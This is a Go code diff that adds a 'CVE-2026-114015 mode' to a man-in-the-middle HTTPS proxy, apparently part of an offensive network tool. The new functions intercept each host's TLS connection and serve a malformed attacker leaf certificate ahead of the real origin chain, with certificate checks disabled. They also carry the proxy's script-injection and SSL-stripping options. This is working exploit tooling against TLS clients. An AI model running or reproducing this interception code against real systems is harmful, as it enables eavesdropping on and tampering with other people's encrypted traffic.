@@ -338,6 +338,36 @@ func (p *HTTPProxy) TLSConfigFromCA(ca *tls.Certificate) func(host string, ctx *
 	}
 }
 
+// TLSConfigForCVE2026114015 returns a goproxy TLS config callback that serves a
+// CVE-2026-114015 malformed leaf followed by the real origin certificate chain.
+func (p *HTTPProxy) TLSConfigForCVE2026114015(provider *btls.CVE2026114015Provider) func(host string, ctx *goproxy.ProxyCtx) (*tls.Config, error) {
+	return func(host string, ctx *goproxy.ProxyCtx) (*tls.Config, error) {
+		parts := strings.SplitN(host, ":", 2)
+		hostname := parts[0]
+		port := 443
+		if len(parts) > 1 {
+			if parsed, err := strconv.Atoi(parts[1]); err == nil {
+				port = parsed
+			}
+		}
+		cert, err := provider.CertificateForHost(hostname, port)
+		if err != nil {
+			p.Warning("cannot build CVE-2026-114015 certificate chain for %s:%d: %s", hostname, port, err)
+			return nil, err
+		}
+		p.Debug("serving CVE-2026-114015 malformed leaf chain for %s:%d (%d origin certs)", hostname, port, len(cert.Certificate)-1)
+		return &tls.Config{
+			InsecureSkipVerify: true,
+			MinVersion:         tls.VersionTLS12,
+			Certificates:       []tls.Certificate{*cert},
+			GetConfigForClient: func(hello *tls.ClientHelloInfo) (*tls.Config, error) {
+				p.logClientHello(hostname, port, hello, false)
+				return nil, nil
+			},
+		}, nil
+	}
+}
+
 // logClientHello logs the capabilities advertised by the client so that a
 // failed interception can be diagnosed: a client that does not offer an
 // ECDSA P-384 signature algorithm can never accept a certificate signed by the
@@ -401,6 +431,28 @@ func (p *HTTPProxy) ConfigureTLS(address string, proxyPort int, httpPort int, do
 		TLSConfig: p.TLSConfigFromCA(ca),
 	})
 
+	return nil
+}
+
+// ConfigureTLSMalformedLeaf configures the proxy in CVE-2026-114015 mode:
+// each intercepted host receives the malformed attacker leaf followed by the
+// real origin's certificate chain. CA signing settings are not used.
+func (p *HTTPProxy) ConfigureTLSMalformedLeaf(address string, proxyPort int, httpPort int, doRedirect bool,
+	scriptPath string, jsToInject string, stripSSL bool) error {
+	provider, err := btls.NewCVE2026114015Provider()
+	if err != nil {
+		return err
+	}
+	if err := p.Configure(address, proxyPort, httpPort, doRedirect, scriptPath, jsToInject, stripSSL); err != nil {
+		return err
+	}
+	p.LeafBits = 0
+	p.isTLS = true
+	p.Name = "https.proxy"
+	p.connectAction.Store(&goproxy.ConnectAction{
+		Action:    goproxy.ConnectMitm,
+		TLSConfig: p.TLSConfigForCVE2026114015(provider),
+	})
 	return nil
 }
 
